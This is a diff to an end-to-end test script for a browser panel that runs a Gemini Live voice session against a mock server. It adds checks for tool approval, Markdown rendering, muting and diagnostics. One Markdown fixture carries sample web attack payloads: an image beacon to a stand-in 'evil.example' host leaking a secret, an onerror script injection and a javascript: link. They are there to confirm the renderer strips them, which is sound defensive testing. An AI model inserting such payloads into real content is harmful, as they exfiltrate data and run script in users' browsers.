@@ -78,6 +78,7 @@ class MockLive:
         self.audio_chunks = 0
         self.audio_mime = None
         self.video_frames = 0
+        self.last_audio = None
         self.contexts = []  # clientContent messages (page context, late results)
 
     def context_texts(self):
@@ -98,6 +99,7 @@ class MockLive:
                 realtime = message.get("realtimeInput") or {}
                 if "audio" in realtime:
                     self.audio_chunks += 1
+                    self.last_audio = realtime["audio"]["data"]
                     self.audio_mime = realtime["audio"]["mimeType"]
                 elif "video" in realtime:
                     self.video_frames += 1
@@ -402,7 +404,7 @@ async def main():
         setup = mock.setups[0] if mock.setups else {}
         check("setup message is sent", bool(setup))
         check("setup names the model", setup.get("model") == "models/gemini-3.8-live", setup.get("model"))
-        check("setup declares all tools", len(setup.get("tools", [{}])[0].get("functionDeclarations", [])) == 19)
+        check("setup declares all tools", len(setup.get("tools", [{}])[0].get("functionDeclarations", [])) == 20)
         check("setup enables compression, resumption and transcripts", all(k in setup for k in ["contextWindowCompression", "sessionResumption", "inputAudioTranscription", "outputAudioTranscription"]))
         check("setup asks for audio", setup.get("generationConfig", {}).get("responseModalities") == ["AUDIO"])
         declarations = setup.get("tools", [{}])[0].get("functionDeclarations", [])
@@ -458,6 +460,12 @@ async def main():
         await mock.send({"toolCall": {"functionCalls": [{"id": "call-2", "name": "click", "args": {"ref": live_counter}}]}})
         await panel.locator(".approval:not([data-closed])").wait_for(timeout=6000)
         check("status shows that approval is pending", await panel.inner_text("#statusText") == "Waiting for your approval")
+        mock.last_audio = None
+        for _ in range(40):
+            if mock.last_audio:
+                break
+            await asyncio.sleep(0.05)
+        check("the microphone sends silence while a tool call is in progress", bool(mock.last_audio) and not any(base64.b64decode(mock.last_audio)))
         await mock.send({"toolCallCancellation": {"ids": ["call-2"]}})
         await panel.locator(".approval[data-closed]", has_text="Cancelled").last.wait_for(timeout=5000)
         await asyncio.sleep(0.6)
@@ -470,6 +478,45 @@ async def main():
         event = await mock.next_event()
         response = (event.get("toolResponse", {}).get("functionResponses") or [{}])[0]
         check("approved tool call acts and answers", response.get("id") == "call-3" and response.get("response", {}).get("result", {}).get("done", "").startswith("Clicked") and await seen("document.getElementById('count').textContent") == str(int(count_before) + 1), json.dumps(event)[:300])
+
+        # A formatted document in the panel, with unsafe parts removed.
+        markdown = "\n".join([
+            "## Step by step",
+            "1. Read the **brief**",
+            "2. Draft a plan",
+            "",
+            "| Phase | Time |",
+            "| --- | --- |",
+            "| Plan | 1 day |",
+            "",
+            "![tracker](http://evil.example/leak?q=secret) <img src=x onerror=alert(1)>",
+            "[docs](https://example.com/docs) and [bad](javascript:alert(1))",
+        ])
+        await mock.send({"toolCall": {"functionCalls": [{"id": "call-doc", "name": "show_in_panel", "args": {"title": "Challenge brief", "markdown": markdown}}]}})
+        event = await mock.next_event()
+        response = (event.get("toolResponse", {}).get("functionResponses") or [{}])[0]
+        check("show_in_panel answers", response.get("id") == "call-doc" and response.get("response", {}).get("result", {}).get("shown") is True, json.dumps(event)[:200])
+        doc = panel.locator(".doc").last
+        check("the document is rendered from Markdown", await doc.locator(".doc-title").inner_text() == "Challenge brief" and await doc.locator("h2").count() == 1 and await doc.locator("ol > li").count() == 2 and await doc.locator("table td").count() == 2 and await doc.locator("strong").count() == 1)
+        check("images are dropped and raw HTML is shown as text, never run", await doc.locator("img").count() == 0 and await doc.locator("[onerror]").count() == 0 and "<img src=x onerror=alert(1)>" in await doc.inner_text())
+        check("document links open in a new tab and javascript: links are dropped", await doc.locator('a[href="https://example.com/docs"][target="_blank"][rel="noopener noreferrer"]').count() == 1 and await doc.locator('a[href^="javascript"]').count() == 0)
+
+        # Voice off: no playback, and Gemini is told.
+        contexts_before = len(mock.contexts)
+        await panel.click("#speakerBtn")
+        await until("() => deepview.state.settings.speaker === false", 3000)
+        for _ in range(30):
+            if len(mock.contexts) > contexts_before:
+                break
+            await asyncio.sleep(0.1)
+        check("turning the voice off tells Gemini", any(t.startswith("[Panel] The user turned spoken replies off") for t in mock.context_texts()[contexts_before:]))
+        await mock.send({"serverContent": {"modelTurn": {"parts": [{"inlineData": {"mimeType": "audio/pcm;rate=24000", "data": pcm_tone(0.5)}}]}}})
+        await mock.send({"serverContent": {"outputTranscription": {"text": "Muted reply."}}})
+        await mock.send({"serverContent": {"turnComplete": True}})
+        await asyncio.sleep(0.4)
+        check("with the voice off, replies are shown but not played", not await panel.evaluate("deepview.state.playing") and await panel.locator(".msg.ai .text", has_text="Muted reply.").count() == 1 and await panel.get_attribute("#speakerBtn", "aria-pressed") == "false")
+        await panel.click("#speakerBtn")
+        await until("() => deepview.state.settings.speaker === true", 3000)
 
         # Gemini drops a running call when it hears sound. A finished read must
         # still reach it, as context, and the dropped call must not be answered.
@@ -527,6 +574,9 @@ async def main():
         await until("() => deepview.state.active === true", 8000)
         await panel.click("#sessionBtn")
         await until("() => deepview.state.active === false", 5000)
+        diagnostics = "\n".join(await panel.evaluate("deepview.diag"))
+        check("diagnostics record tool calls, failures and cancellations", all(s in diagnostics for s in ["tool call get_page_snapshot", "tool show_in_panel ok", "gemini: cancelled tool calls", "connecting"]), diagnostics[-600:])
+        check("diagnostics never contain the API key or typed text", "test-key" not in diagnostics and "what is on this page" not in diagnostics)
         check("no errors in the panel", not panel_errors, "; ".join(panel_errors)[:500])
 
         await context.close()
